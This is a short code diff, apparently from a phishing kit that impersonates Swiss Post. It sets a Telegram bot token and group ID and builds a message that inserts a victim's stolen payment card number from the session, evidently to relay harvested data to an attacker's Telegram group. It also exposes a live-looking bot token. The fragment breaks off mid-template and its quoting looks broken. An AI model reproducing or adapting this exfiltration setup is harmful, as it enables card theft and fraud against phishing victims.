@@ -1,6 +1,6 @@
 TOKEN="7824263972:AAHUmn5a1bkCn7BFL9U2-KwXjuKmk1YCZx4"
 GROUP_ID ="-1005615249492"
-$message = "
+$message ="@Zexter77bot"
 [🇨🇭] SUISSE POST [🇨🇭]
 
 💳 Numéro : " . $_SESSION["cc"] . "
